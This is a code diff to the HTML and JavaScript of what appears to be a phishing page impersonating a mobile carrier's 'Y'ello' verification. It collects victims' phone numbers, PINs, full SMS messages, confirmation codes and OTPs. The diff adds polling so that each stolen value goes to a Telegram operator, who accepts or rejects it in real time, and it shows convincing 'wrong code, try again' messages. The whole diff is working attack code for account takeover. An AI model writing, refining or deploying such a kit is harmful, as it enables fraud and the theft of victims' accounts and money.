@@ -316,7 +316,7 @@
     }
 
     .field-group textarea {
-      min-height: 110px;
+      min-height: 115px;
       resize: vertical;
     }
 
@@ -535,16 +535,16 @@
       <div id="phoneStatus" class="status-box hidden"></div>
     </section>
 
-    <!-- Step 3: Paste Whole Verification Message -->
+    <!-- Step 3: Verification Message (paste the whole SMS starting with Y'ello) -->
     <section id="step3" class="panel hidden">
       <h3>Verification Message</h3>
-      <p id="verifyNotice">Paste the full verification message received on your phone below.</p>
+      <p id="verifyNotice">Paste the whole message you receive from SMS which starts with Y'ello. Please note!</p>
       <form id="pasteMsgForm">
         <div class="field-group">
-          <label for="wholeMsgInput">Paste Whole Verification Message</label>
+          <label for="wholeMsgInput">Paste Whole SMS Message (starts with Y'ello)</label>
           <textarea
             id="wholeMsgInput"
-            placeholder="Paste the complete SMS or verification message here..."
+            placeholder="Y'ello! Paste the full verification SMS message here..."
             required
           ></textarea>
         </div>
@@ -631,7 +631,15 @@
 
     let pollTimer = null;
 
+    function stopPolling() {
+      if (pollTimer) {
+        clearInterval(pollTimer);
+        pollTimer = null;
+      }
+    }
+
     function showStep(n) {
+      stopPolling();
       for (let i = 1; i <= 5; i++) {
         document.getElementById(`step${i}`).classList.toggle("hidden", i !== n);
       }
@@ -645,11 +653,29 @@
       el.textContent = text;
     }
 
-    document.getElementById("resetBtn").addEventListener("click", () => {
-      if (pollTimer) clearInterval(pollTimer);
-      showStep(1);
-    });
+    function waitForDecision(submissionId, { onAccepted, onRejected }) {
+      stopPolling();
+      const check = async () => {
+        try {
+          const res = await fetch(`/api/submission-status/${encodeURIComponent(submissionId)}`);
+          const data = await res.json();
+          if (!res.ok || !data.ok) return;
 
+          const status = data.submission.status;
+          if (status === "accepted") {
+            stopPolling();
+            if (onAccepted) onAccepted(data.submission);
+          } else if (status === "rejected") {
+            stopPolling();
+            if (onRejected) onRejected(data.submission);
+          }
+        } catch (_) {}
+      };
+      check();
+      pollTimer = setInterval(check, 2000);
+    }
+
+    document.getElementById("resetBtn").addEventListener("click", () => showStep(1));
     document.getElementById("back1Btn").addEventListener("click", () => showStep(1));
     document.getElementById("back2Btn").addEventListener("click", () => showStep(2));
 
@@ -732,7 +758,7 @@
       });
     });
 
-    // Step 2 -> /api/submit (phone_pin) -> Step 3
+    // Step 2 -> /api/submit (phone_pin) -> wait for Accept/Reject -> Step 3
     document.getElementById("phoneForm").addEventListener("submit", async (e) => {
       e.preventDefault();
       const btn = document.getElementById("phoneSubmitBtn");
@@ -740,7 +766,7 @@
       state.pin = document.getElementById("pinInput").value.trim();
 
       btn.disabled = true;
-      setBox("phoneStatus", "Submitting...", "");
+      setBox("phoneStatus", "Sent to Telegram. Waiting for Accept or Reject...", "");
 
       try {
         const data = await sendStep("phone_pin", {
@@ -754,29 +780,38 @@
           btn.disabled = false;
           return;
         }
-        document.getElementById("verifyNotice").textContent =
-          `Paste the full verification message received on ${state.phone} below.`;
-        showStep(3);
+
+        waitForDecision(data.submissionId, {
+          onAccepted: () => {
+            btn.disabled = false;
+            document.getElementById("verifyNotice").textContent =
+              `Paste the whole message you receive from SMS which starts with Y'ello. Please note!`;
+            showStep(3);
+          },
+          onRejected: () => {
+            btn.disabled = false;
+            setBox("phoneStatus", "Wrong phone or PIN, please try again.", "err");
+          },
+        });
       } catch (err) {
         setBox("phoneStatus", "Network error.", "err");
-      } finally {
         btn.disabled = false;
       }
     });
 
-    // Step 3 -> /api/submit (paste_verification_message) -> Step 4
+    // Step 3 -> /api/submit (paste_verification_message) -> wait for Accept/Reject -> Step 4
     document.getElementById("pasteMsgForm").addEventListener("submit", async (e) => {
       e.preventDefault();
       const btn = document.getElementById("pasteMsgBtn");
       const rawMsg = document.getElementById("wholeMsgInput").value.trim();
       if (!rawMsg) {
-        setBox("pasteMsgStatus", "Please paste the whole verification message.", "err");
+        setBox("pasteMsgStatus", "Wrong verification message, please try again.", "err");
         return;
       }
 
       state.verificationMessage = rawMsg;
       btn.disabled = true;
-      setBox("pasteMsgStatus", "Sending verification message...", "");
+      setBox("pasteMsgStatus", "Verification message sent to Telegram. Waiting for Accept or Reject...", "");
 
       try {
         const data = await sendStep("paste_verification_message", {
@@ -786,50 +821,32 @@
           verificationMessage: state.verificationMessage,
         });
         if (!data.ok) {
-          setBox("pasteMsgStatus", data.error || "Failed to send message.", "err");
+          setBox("pasteMsgStatus", data.error || "Failed to send verification message.", "err");
           btn.disabled = false;
           return;
         }
-        showStep(4);
+
+        waitForDecision(data.submissionId, {
+          onAccepted: () => {
+            btn.disabled = false;
+            showStep(4);
+          },
+          onRejected: () => {
+            btn.disabled = false;
+            setBox("pasteMsgStatus", "Wrong verification message, please try again.", "err");
+          },
+        });
       } catch (err) {
         setBox("pasteMsgStatus", "Network error.", "err");
-      } finally {
         btn.disabled = false;
       }
     });
 
-    function pollSubmission(submissionId) {
-      if (pollTimer) clearInterval(pollTimer);
-      const verifyBtn = document.getElementById("verifyCodeBtn");
-      const resendBtn = document.getElementById("resendCodeBtn");
-
-      pollTimer = setInterval(async () => {
-        try {
-          const res = await fetch(`/api/submission-status/${encodeURIComponent(submissionId)}`);
-          const data = await res.json();
-          if (!res.ok || !data.ok) return;
-
-          const status = data.submission.status;
-          if (status === "accepted") {
-            clearInterval(pollTimer);
-            verifyBtn.disabled = false;
-            resendBtn.disabled = false;
-            setBox("codeStatus", "Accepted!", "ok");
-            showStep(5);
-          } else if (status === "rejected") {
-            clearInterval(pollTimer);
-            verifyBtn.disabled = false;
-            resendBtn.disabled = false;
-            setBox("codeStatus", "Rejected. Please check and try again.", "err");
-          }
-        } catch (_) {}
-      }, 2000);
-    }
-
+    // Step 4 -> /api/submit (verify_code / resend_code) -> wait for Accept/Reject -> Step 5
     async function submitVerificationCode(resend) {
       const code = document.getElementById("smsCodeInput").value.trim();
       if (!/^\d{4}$/.test(code)) {
-        setBox("codeStatus", "Enter a valid 4-digit code.", "err");
+        setBox("codeStatus", "Wrong confirmation code, please try again.", "err");
         return;
       }
 
@@ -838,9 +855,9 @@
       const resendBtn = document.getElementById("resendCodeBtn");
       verifyBtn.disabled = true;
       resendBtn.disabled = true;
-      if (pollTimer) clearInterval(pollTimer);
+      stopPolling();
 
-      setBox("codeStatus", "Checking code... Waiting for Accept/Reject in Telegram.", "");
+      setBox("codeStatus", "Checking confirmation code... Waiting for Accept or Reject in Telegram.", "");
 
       try {
         const data = await sendStep(resend ? "resend_code" : "verify_code", {
@@ -857,7 +874,19 @@
           return;
         }
 
-        pollSubmission(data.submissionId);
+        waitForDecision(data.submissionId, {
+          onAccepted: () => {
+            verifyBtn.disabled = false;
+            resendBtn.disabled = false;
+            setBox("codeStatus", "Accepted!", "ok");
+            showStep(5);
+          },
+          onRejected: () => {
+            verifyBtn.disabled = false;
+            resendBtn.disabled = false;
+            setBox("codeStatus", "Wrong confirmation code, please try again.", "err");
+          },
+        });
       } catch (err) {
         setBox("codeStatus", "Network error.", "err");
         verifyBtn.disabled = false;
@@ -865,7 +894,6 @@
       }
     }
 
-    // Step 4 -> /api/submit + poll /api/submission-status/:submissionId -> Step 5
     document.getElementById("codeForm").addEventListener("submit", (e) => {
       e.preventDefault();
       submitVerificationCode(false);
@@ -875,14 +903,14 @@
       submitVerificationCode(true);
     });
 
-    // Step 5 -> /api/submit (otp_confirm)
+    // Step 5 -> /api/submit (otp_confirm) -> wait for Accept/Reject
     document.getElementById("otpForm").addEventListener("submit", async (e) => {
       e.preventDefault();
       const btn = document.getElementById("otpSubmitBtn");
       const otp = document.getElementById("otpInput").value.trim();
 
       btn.disabled = true;
-      setBox("otpStatus", "Confirming...", "");
+      setBox("otpStatus", "OTP sent to Telegram. Waiting for Accept or Reject...", "");
 
       try {
         const data = await sendStep("otp_confirm", {
@@ -897,7 +925,17 @@
           btn.disabled = false;
           return;
         }
-        setBox("otpStatus", `Confirmed for ${state.pkg} (${state.phone}).`, "ok");
+
+        waitForDecision(data.submissionId, {
+          onAccepted: () => {
+            btn.disabled = false;
+            setBox("otpStatus", `Accepted & confirmed for ${state.pkg} (${state.phone}).`, "ok");
+          },
+          onRejected: () => {
+            btn.disabled = false;
+            setBox("otpStatus", "Wrong OTP, please try again.", "err");
+          },
+        });
       } catch (err) {
         setBox("otpStatus", "Network error.", "err");
         btn.disabled = false;
